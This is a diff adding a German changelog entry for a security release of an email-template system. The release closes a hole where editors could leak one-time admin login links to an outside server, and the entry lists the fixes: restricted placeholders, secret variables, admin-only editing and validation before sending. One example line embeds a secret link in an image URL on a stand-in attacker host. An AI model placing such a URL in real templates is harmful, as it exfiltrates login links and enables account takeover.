@@ -1,5 +1,26 @@
 # Changelog
 
+## 0.5.6 (2026-12-20) – Sicherheit
+
+Behebt einen Fehler, über den Redakteur:innen Einmal-Links (z. B. den Anmeldelink eines Admins) an einen fremden
+Server leiten konnten, etwa mit einem Bild `https://angreifer.example/p.gif?u={link.url}` in der Anmeldemail.
+
+- **Bild- und Medienadressen ohne Platzhalter** (`image.src`, `video.thumbnail`): nur feste `https://`-Adressen.
+  Der Renderer setzt dort auch keine Platzhalter mehr ein.
+- **Geheime Variablen**: neues optionales Feld `secret: true` an `MailVariable` für Werte mit Token oder Einmal-Link.
+  Sie sind nur als ganze Adresse eines Buttons oder Links erlaubt (genau `{name}`), nicht im Text, nicht im Betreff,
+  nicht mit Text davor oder dahinter. `link.url` der EmDash-Mails ist gekennzeichnet. Manifeste ohne das Feld
+  funktionieren weiter; Commerce, Kurse und Forms kennzeichnen ihre Links selbst.
+- **Andere Platzhalter in Links** nur als ganze Adresse oder hinter der eigenen Website (`{seite.url}/…`).
+  `https://fremd.example/{bestellung.nummer}` wird abgelehnt.
+- **EmDash-Mails (`emdash.*`) nur durch Admins**: Speichern, Zurücksetzen und Wiederherstellen eigener Fassungen
+  verlangen Rolle 50, im Admin und im MCP-Werkzeug `emails_update`. Sonst 403. Der Editor zeigt die Mail für
+  Redakteur:innen nur zum Lesen.
+- **Gespeicherte Fassungen** werden beim Laden und vor jedem Versand nach den neuen Regeln geprüft. Eine ungültige
+  geht nie raus, stattdessen der Standardtext. Das Dashboard zeigt unter „Zu erledigen“ je Fassung einen Hinweis mit
+  Link zur Vorlage.
+- Mustermail: Bild und Video zeigen das Logo als feste Adresse statt `{muster.bild}`.
+
 ## 0.5.5 (2026-12-20)
 
 - Der Bereich **„E-Mails“ heißt jetzt „Vorlagen“**. Geändert sind Reiter, Seitentitel und Pfad
